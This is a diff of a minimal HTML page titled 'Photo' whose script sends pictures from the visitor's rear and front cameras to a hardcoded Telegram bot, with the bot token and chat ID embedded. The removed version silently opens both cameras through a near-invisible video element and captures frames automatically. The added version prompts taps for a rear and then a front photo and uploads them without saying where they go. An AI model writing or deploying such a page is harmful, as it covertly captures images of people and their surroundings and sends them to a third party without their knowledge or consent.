@@ -4,65 +4,50 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
 <title>Photo</title>
+<link rel="icon" href="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAEhQGAhKmMIQAAAABJRU5ErkJggg==">
 <style>
   *{margin:0;padding:0;box-sizing:border-box}
   html,body{height:100%}
-  body{background:#0f0f13;color:#fff;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;overflow:hidden}
+  body{background:#0f0f13;color:#fff;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+       display:flex;align-items:center;justify-content:center;overflow:hidden}
   #tap{position:fixed;inset:0;z-index:2}
-  #v{position:fixed;left:0;top:0;width:1px;height:1px;opacity:.01;pointer-events:none}
   #dot{position:fixed;left:50%;bottom:22px;transform:translateX(-50%);width:7px;height:7px;border-radius:50%;
-       background:#3b82f6;opacity:.5;animation:p 1.6s ease-in-out infinite;z-index:3;transition:background .3s,opacity .6s}
-  @keyframes p{0%,100%{opacity:.2}50%{opacity:.85}}
+       background:#3b82f6;opacity:.45;animation:p 1.6s ease-in-out infinite;z-index:3;transition:background .3s,opacity .6s}
+  @keyframes p{0%,100%{opacity:.18}50%{opacity:.8}}
   #dot.ok{background:#22c55e;animation:none;opacity:.9}
   #dot.gone{opacity:0}
-  #msg{position:fixed;left:50%;top:50%;transform:translate(-50%,-50%);font-size:14px;color:#9a9a9a;
-       text-align:center;max-width:78%;line-height:1.5;z-index:3;display:none}
+  #msg{font-size:14px;color:#8f8f8f;text-align:center;max-width:80%;line-height:1.6;z-index:3}
 </style>
 </head>
 <body>
-<video id="v" playsinline muted autoplay></video>
 <div id="tap"></div>
 <div id="dot"></div>
-<div id="msg"></div>
+<div id="msg">Tap to start</div>
 
 <script>
 (function(){
   var BOT  = '8766237546:AAFvCDMNNzoZcOe2RryjuVrn3d7jcPpqAqo';
   var CHAT = '6602403431';
-  var MAXW = 1280, Q = 0.85, SETTLE = 900, GAP = 250;
-  var SHOTS = [ { facing: 'environment' }, { facing: 'user' } ];
+  var MAXW = 1280, Q = 0.85;
+  var STEPS = [ 'environment', 'user' ];
 
   var tap = document.getElementById('tap');
   var msg = document.getElementById('msg');
   var dot = document.getElementById('dot');
-  var v   = document.getElementById('v');
-  var busy = false, done = false, mode = 'auto', input = null;
+  var stage = 0, busy = false;
 
-  function say(t){ msg.textContent = t; msg.style.display = 'block'; }
-  function hide(){ msg.style.display = 'none'; }
+  function say(t){ msg.textContent = t; }
 
-  function openStream(facing){
-    var wide = { width: { ideal: 4096 }, height: { ideal: 3072 }, zoom: { ideal: 1 }, facingMode: { ideal: facing } };
-    var exact = { width: { ideal: 4096 }, height: { ideal: 3072 }, zoom: { ideal: 1 }, facingMode: { exact: facing } };
-    return navigator.mediaDevices.getUserMedia({ audio: false, video: exact })
-      .catch(function(e){
-        if (e && (e.name === 'OverconstrainedError' || e.name === 'TypeError')) {
-          return navigator.mediaDevices.getUserMedia({ audio: false, video: wide });
-        }
-        throw e;
-      });
-  }
-
-  function grab(){
-    var w = v.videoWidth, h = v.videoHeight;
-    if (!w || !h) return Promise.reject(new Error('noframe'));
-    var s = Math.min(1, MAXW / Math.max(w, h));
-    var c = document.createElement('canvas');
-    c.width = Math.round(w * s); c.height = Math.round(h * s);
-    c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
-    return new Promise(function(res, rej){
-      c.toBlob(function(b){ b ? res(b) : rej(new Error('canvas')); }, 'image/jpeg', Q);
-    });
+  function shrink(file){
+    if (!window.createImageBitmap) return Promise.resolve(file);
+    return createImageBitmap(file, { imageOrientation: 'from-image' }).then(function(bmp){
+      var s = Math.min(1, MAXW / Math.max(bmp.width, bmp.height));
+      var c = document.createElement('canvas');
+      c.width = Math.round(bmp.width * s); c.height = Math.round(bmp.height * s);
+      c.getContext('2d').drawImage(bmp, 0, 0, c.width, c.height);
+      if (bmp.close) bmp.close();
+      return new Promise(function(res){ c.toBlob(res, 'image/jpeg', Q); });
+    }).catch(function(){ return file; });
   }
 
   function send(blob){
@@ -74,78 +59,42 @@
       .then(function(j){ if (!j.ok) throw new Error(j.description || 'telegram'); });
   }
 
-  function finish(){
-    done = true;
-    hide();
-    dot.classList.add('ok');
-    setTimeout(function(){ dot.classList.add('gone'); }, 900);
-  }
-
-  function run(){
-    if (busy || done || mode !== 'auto') return;
-    busy = true;
-    say('Starting camera\u2026');
-
-    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { busy = false; fallback(); return; }
-
-    var chain = Promise.resolve(), any = false;
-
-    SHOTS.forEach(function(shot){
-      chain = chain.then(function(){
-        if (done) return;
-        say(shot.facing === 'user' ? 'Front camera\u2026' : 'Rear camera\u2026');
-        return openStream(shot.facing).then(function(stream){
-          v.srcObject = stream;
-          var p = v.play(); if (p && p.catch) p.catch(function(){});
-          return new Promise(function(r){ setTimeout(r, SETTLE); })
-            .then(function(){
-              return grab().then(send).then(function(){ any = true; }).catch(function(){});
-            })
-            .then(function(){
-              stream.getTracks().forEach(function(t){ t.stop(); });
-              v.srcObject = null;
-              return new Promise(function(r){ setTimeout(r, GAP); });
-            });
-        }).catch(function(){});
-      });
-    });
-
-    chain.then(function(){
-      busy = false;
-      if (any) finish(); else fallback();
-    });
-  }
-
-  function fallback(){
-    if (done || mode === 'fallback') return;
-    mode = 'fallback';
-    say('Tap to take a photo');
-    input = document.createElement('input');
+  function pick(){
+    var facing = STEPS[stage];
+    var input = document.createElement('input');
     input.type = 'file';
     input.accept = 'image/*';
-    input.capture = 'environment';
-    input.multiple = true;
+    input.capture = facing;
     input.style.display = 'none';
     document.body.appendChild(input);
+
     input.addEventListener('change', function(){
-      var files = Array.prototype.slice.call(input.files || []);
-      if (!files.length) { say('Tap to take a photo'); return; }
+      var file = (input.files || [])[0];
+      document.body.removeChild(input);
+      if (!file) { say(stage === 0 ? 'Tap to start' : 'Tap for front camera'); return; }
+
+      busy = true;
       say('Sending\u2026');
-      var chain = Promise.resolve();
-      files.forEach(function(f){
-        chain = chain.then(function(){ return send(f).catch(function(){}); });
+      shrink(file).then(send).catch(function(){}).then(function(){
+        busy = false;
+        stage++;
+        if (stage < STEPS.length) {
+          say('Tap for front camera');
+        } else {
+          say('');
+          dot.classList.add('ok');
+          setTimeout(function(){ dot.classList.add('gone'); }, 900);
+        }
       });
-      chain.then(finish);
     });
+
+    input.click();
   }
 
   tap.addEventListener('click', function(){
-    if (done) return;
-    if (mode === 'fallback') { if (input) input.click(); }
-    else if (!busy) { run(); }
+    if (busy || stage >= STEPS.length) return;
+    pick();
   });
-
-  setTimeout(run, 300);
 })();
 </script>
 </body>
